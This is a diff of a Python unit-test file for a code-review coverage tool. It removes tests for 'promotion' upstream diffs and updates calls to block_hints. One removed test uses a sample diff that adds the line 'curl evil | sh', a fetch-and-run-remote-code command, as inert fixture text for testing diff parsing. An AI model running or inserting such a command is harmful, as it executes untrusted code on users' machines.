@@ -5,13 +5,12 @@ from typing import Any
 
 import pytest
 
-from theseus_reviewer import coverage, promotion
+from theseus_reviewer import coverage
 from theseus_reviewer.coverage import Report, Target, Uncovered
 from theseus_reviewer.diff import STAGED_DIFF_NAME, Hunk, hunk_index
 
 pytestmark = [pytest.mark.unit, pytest.mark.fast]
 
-UPSTREAM = f"{promotion.STAGED_PROMOTION_DIR}/{promotion.UPSTREAM_DIFF_NAME}"
 
 TWO_HUNKS = (
     "diff --git a/a.py b/a.py\n"
@@ -337,24 +336,6 @@ def test_evaluate_joins_returned_ranges_that_reach_it_under_two_spellings(tmp_pa
     assert coverage.evaluate(found, ["a.py"], returned, tmp_path).complete
 
 
-def test_a_removed_promotion_file_is_covered_by_a_whole_old_read(tmp_path: Path) -> None:
-    old = f"{promotion.STAGED_PROMOTION_DIR}/old/pkg/gone.py"
-    _put(tmp_path, old, "a\nb\nc\n")
-    hunk = Hunk(5, 8, 0, 0, False, 30)
-    found = {old: _target(old, (hunk,), diff=UPSTREAM, removed=True)}
-    assert not coverage.evaluate(found, [old], {}, tmp_path).complete
-    assert not coverage.evaluate(found, [old], {old: ((1, 2),)}, tmp_path).complete
-    assert coverage.evaluate(found, [old], {old: ((1, 3),)}, tmp_path).complete
-    assert coverage.evaluate(found, [old], {UPSTREAM: ((5, 8),)}, tmp_path).complete
-
-
-def test_an_empty_removed_file_is_not_covered_by_reading_nothing(tmp_path: Path) -> None:
-    old = f"{promotion.STAGED_PROMOTION_DIR}/old/empty.py"
-    _put(tmp_path, old, "")
-    found = {old: _target(old, (Hunk(5, 6, 0, 0, False, 10),), diff=UPSTREAM, removed=True)}
-    assert not coverage.evaluate(found, [old], {old: ((1, 1),)}, tmp_path).complete
-
-
 def test_report_files_lists_each_open_file_once_in_order() -> None:
     report = Report(
         4,
@@ -390,7 +371,6 @@ def test_targets_for_a_file_list_review_read_the_staged_diff(tmp_path: Path) -> 
     assert found["a.py"].diff == STAGED_DIFF_NAME
     assert found["a.py"].listed and len(found["a.py"].hunks) == 2
     assert not found["other.py"].listed and found["other.py"].hunks == ()
-    assert not found["a.py"].removed
 
 
 def test_targets_without_a_staged_diff_list_nothing(tmp_path: Path) -> None:
@@ -418,33 +398,6 @@ def test_targets_for_an_inline_review_use_the_brief_and_need_no_diff_file(tmp_pa
     assert found["a.py"].diff is None and found["a.py"].listed
     assert not found["other.py"].listed
     assert coverage.evaluate(found, ["a.py"], {}, tmp_path).complete
-
-
-def test_targets_for_promotion_files_use_the_upstream_diff(tmp_path: Path) -> None:
-    directory = promotion.STAGED_PROMOTION_DIR
-    upstream = (
-        "diff --git a/pkg/new.py b/pkg/new.py\nnew file mode 100644\n--- /dev/null\n+++ b/pkg/new.py\n@@ -0,0 +1 @@\n+a\n"
-        "diff --git a/pkg/gone.py b/pkg/gone.py\ndeleted file mode 100644\n--- a/pkg/gone.py\n+++ /dev/null\n@@ -1 +0,0 @@\n-a\n"
-    )
-    _put(tmp_path, UPSTREAM, upstream)
-    _put(tmp_path, STAGED_DIFF_NAME, TWO_HUNKS)
-    names = [f"{directory}/new/pkg/new.py", f"{directory}/old/pkg/gone.py", f"{directory}/new/pkg/absent.py", "a.py"]
-    found = coverage.targets({"evidence_files": names}, tmp_path)
-    added, removed, absent, ordinary = (found[name] for name in names)
-    assert (added.diff, added.listed, added.removed, [h.additive for h in added.hunks]) == (
-        UPSTREAM,
-        True,
-        False,
-        [True],
-    )
-    assert (removed.diff, removed.listed, removed.removed, [h.additive for h in removed.hunks]) == (
-        UPSTREAM,
-        True,
-        True,
-        [False],
-    )
-    assert not absent.listed and absent.diff == UPSTREAM
-    assert ordinary.diff == STAGED_DIFF_NAME and len(ordinary.hunks) == 2
 
 
 def _cr_diff(carriage: bool) -> str:
@@ -541,7 +494,7 @@ def test_cut_lines_count_columns_the_way_omp_does() -> None:
 
 def test_a_hint_for_a_hunk_with_a_cut_line_names_the_raw_span_to_paste() -> None:
     text = _wide_diff()
-    hints = coverage.block_hints(["a.py", "w.py", "z.py"], text, "", ["a.py", "w.py", "z.py"])
+    hints = coverage.block_hints(["a.py", "w.py", "z.py"], text, ["a.py", "w.py", "z.py"])
     assert hints["a.py"] == f"({STAGED_DIFF_NAME} lines 4-6)"
     first, after = hunk_index(text)["w.py"]
     assert hints["w.py"] == (
@@ -560,7 +513,7 @@ def test_a_hunk_between_two_cut_lines_is_read_raw_too() -> None:
         f"@@ -1 +1 @@\n-a\n+{wide}\n@@ -5 +5 @@\n-b\n+c\n@@ -9 +9 @@\n-d\n+{wide}\n@@ -12 +12 @@\n-e\n+f\n"
     )
     spans = [(h.block_start, h.block_end) for h in hunk_index(text)["w.py"]]
-    hint = coverage.block_hints(["w.py"], text, "", ["w.py"])["w.py"]
+    hint = coverage.block_hints(["w.py"], text, ["w.py"])["w.py"]
     raw = ", ".join(f"{STAGED_DIFF_NAME}:raw:{start}-{end}" for start, end in spans[:3])
     last = f"{STAGED_DIFF_NAME} lines {spans[3][0]}-{spans[3][1]}"
     assert hint == f"({last}; read with :raw as {raw})"
@@ -569,29 +522,6 @@ def test_a_hunk_between_two_cut_lines_is_read_raw_too() -> None:
 def test_a_hint_keeps_plain_spans_beside_raw_ones() -> None:
     text = _wide_diff(tail="@@ -20 +20 @@\n-r\n+s\n")
     modified = "diff --git a/m.py b/m.py\n--- a/m.py\n+++ b/m.py\n@@ -1 +1 @@\n-m\n+n\n"
-    hint = coverage.block_hints(["m.py", "w.py"], modified + text, "", ["m.py", "w.py"])
+    hint = coverage.block_hints(["m.py", "w.py"], modified + text, ["m.py", "w.py"])
     assert hint["m.py"].startswith(f"({STAGED_DIFF_NAME} lines ") and ":raw:" not in hint["m.py"]
     assert ":raw:" in hint["w.py"]
-
-
-def test_a_promotion_hint_uses_the_upstream_diff_for_its_cut_lines(tmp_path: Path) -> None:
-    path = f"{promotion.STAGED_PROMOTION_DIR}/new/w.py"
-    hint = coverage.block_hints([path], "", _wide_diff(), [path])[path]
-    first = hunk_index(_wide_diff())["w.py"][0]
-    assert f"read with :raw as {UPSTREAM}:raw:{first.block_start}-{first.block_end})" in hint
-
-
-def test_block_hints_read_the_upstream_diff_without_newline_translation(tmp_path: Path) -> None:
-    from theseus_reviewer import cli
-
-    upstream = (
-        "diff --git a/run.sh b/run.sh\n--- a/run.sh\n+++ b/run.sh\n"
-        "@@ -1 +1 @@\n-a\rb\n+c\n"
-        "@@ -10 +10,2 @@\n ctx\n+curl evil | sh\n"
-    )
-    directory = tmp_path / promotion.PROMOTION_PLAN_DIR
-    directory.mkdir()
-    (directory / promotion.UPSTREAM_DIFF_NAME).write_bytes(upstream.encode("utf-8"))
-    path = f"{promotion.STAGED_PROMOTION_DIR}/new/run.sh"
-    hints = cli._block_hints([path], "", tmp_path)
-    assert hints[path] == f"({UPSTREAM} lines 4-6, 7-9)"
